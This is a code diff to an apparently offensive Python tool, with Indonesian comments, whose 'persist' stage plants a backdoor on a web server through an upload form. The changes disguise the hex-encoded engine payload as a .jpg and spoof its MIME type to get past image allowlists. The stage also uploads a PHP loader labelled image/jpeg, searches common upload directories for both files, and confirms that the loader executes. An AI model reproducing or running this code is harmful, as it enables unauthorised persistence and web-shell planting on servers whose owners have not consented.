@@ -43,18 +43,20 @@ class S10Persist(BaseStage):
         ajax_headers = {"X-Requested-With": "XMLHttpRequest"}
 
         token = "".join(random.choices(string.ascii_lowercase + string.digits, k=8))
-        engine_name = f"eng_{token}.hex"
+        # P6-4: ekstensi engine pakai .jpg supaya lolos allowlist gambar
+        engine_name = f"eng_{token}.jpg"
         loader_name = f"ldr_{token}.php"
         key = "".join(random.choices(string.ascii_letters + string.digits, k=24))
 
-        # 1. Upload engine (.hex) — teks inert
+        engine_mime = "image/jpeg" if ctx.gates.get("G-MIME") else "application/octet-stream"
+
         engine_hex = ENGINE_BODY.hex().encode("ascii")
-        files_eng = {field_name: (engine_name, engine_hex, "text/plain")}
+        files_eng = {field_name: (engine_name, engine_hex, engine_mime)}
         try:
             polite_delay(0.3, 0.8)
             res_e = ctx.client.post(action_url, files=files_eng, data=data_fields, headers=ajax_headers)
             record_status(ctx, res_e.status_code)
-            print(f"      -> Engine .hex dikirim (status {res_e.status_code})")
+            print(f"      -> Engine {engine_name} dikirim (status {res_e.status_code}, mime {engine_mime})")
         except Exception as e:
             print(f"      [!] Error upload engine: {e}")
             return
@@ -64,9 +66,8 @@ class S10Persist(BaseStage):
         for c in re.findall(r"""["']?([\w\-/\.%]*""" + re.escape(engine_name) + r""")["']?""", res_e.text):
             engine_url = c if c.startswith("http") else base + "/" + c.lstrip("/")
             break
-
         if not engine_url:
-            for d in ["/uploads/", "/files/", "/gallery/", "/uploads/gallery/"]:
+            for d in ["/uploads/gallery/", "/uploads/", "/files/", "/gallery/", "/images/"]:
                 cand = base + d + engine_name
                 vr = ctx.client.get(cand)
                 if vr.status_code == 200:
@@ -74,19 +75,19 @@ class S10Persist(BaseStage):
                     break
 
         if not engine_url:
-            print("      [!] Gagal menemukan URL engine .hex")
+            print("      [!] Engine tidak tertulis -> batalkan persist")
+            ctx.evidence.append("Persist dibatalkan: engine tidak tersimpan")
             return
 
         engine_dir = engine_url.rsplit("/", 1)[0] + "/"
 
-        # 2. Upload loader (.php)
         loader_body = LOADER_TEMPLATE.format(key=key, engine_file=engine_name).encode("utf-8")
         files_ldr = {field_name: (loader_name, loader_body, "image/jpeg")}
         try:
             polite_delay(0.3, 0.8)
             res_l = ctx.client.post(action_url, files=files_ldr, data=data_fields, headers=ajax_headers)
             record_status(ctx, res_l.status_code)
-            print(f"      -> Loader .php dikirim (status {res_l.status_code})")
+            print(f"      -> Loader {loader_name} dikirim (status {res_l.status_code})")
         except Exception as e:
             print(f"      [!] Error upload loader: {e}")
             return
@@ -95,7 +96,6 @@ class S10Persist(BaseStage):
         for c in re.findall(r"""["']?([\w\-/\.%]*""" + re.escape(loader_name) + r""")["']?""", res_l.text):
             loader_url = c if c.startswith("http") else base + "/" + c.lstrip("/")
             break
-
         if not loader_url:
             cand = engine_dir + loader_name
             vr = ctx.client.get(cand)
@@ -106,7 +106,6 @@ class S10Persist(BaseStage):
             print("      [!] Gagal menemukan URL loader")
             return
 
-        # 3. Verifikasi loader
         try:
             v_no = ctx.client.get(loader_url)
             if v_no.status_code == 200 and len(v_no.content) == 0:
